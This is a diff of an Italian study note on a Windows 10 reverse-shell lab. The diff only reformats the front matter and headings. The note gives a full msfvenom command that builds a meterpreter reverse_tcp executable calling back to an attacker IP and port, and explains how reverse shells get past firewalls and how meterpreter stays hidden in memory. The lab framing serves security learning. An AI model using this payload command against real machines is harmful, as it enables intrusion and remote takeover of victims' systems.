@@ -1,9 +1,15 @@
-_Tag:_ #cybersecurity  #hacking #metasploit #laboratorio
-
+---
+title: Reverse shell su windows 10
+description: L'attacco inizia con la creazione dell'eseguibile malevolo tramite lo strumento msfvenom.
+tags:
+  - cybersecurity
+  - hacking
+  - metasploit
+  - laboratorio
 ---
 L'attacco inizia con la creazione dell'eseguibile malevolo tramite lo strumento `msfvenom`. Il comando utilizzato è: `sudo msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.56.1 LPORT=4444 -f exe > ~/victim.exe`.
 
-### Cosa significa "windows/meterpreter/reverse_tcp"
+## Cosa significa "windows/meterpreter/reverse_tcp"
 
 Questo è il cuore tecnico dell'operazione. Analizziamolo per componenti:
 
@@ -11,7 +17,7 @@ Questo è il cuore tecnico dell'operazione. Analizziamolo per componenti:
 - **Reverse TCP**: A differenza di una "Bind Shell" (dove l'attaccante si connette alla vittima), in una **Reverse Shell** è la vittima a iniziare la connessione verso l'attaccante. Questo è fondamentale per superare i firewall, che solitamente bloccano il traffico in entrata ma permettono quello in uscita.
 - **Meterpreter**: È il payload più avanzato di [[Exploitation con Metasploit|Metasploit]]. Non è una semplice shell testuale; è un framework di [[Post-Exploitation|post-exploitation]] che risiede interamente in memoria (non scrive file sul disco, aumentando la furtività) e permette il controllo interattivo completo del sistema compromesso.
 
-### Parametri di Rete: LHOST e LPORT
+## Parametri di Rete: LHOST e LPORT
 
 - **LHOST (Local Host)**: L'indirizzo IP della macchina dell'attaccante (es. 192.168.56.1) a cui il malware deve "telefonare".
 - **LPORT (Local Port)**: La porta sulla quale l'attaccante rimarrà in ascolto (es. 4444).
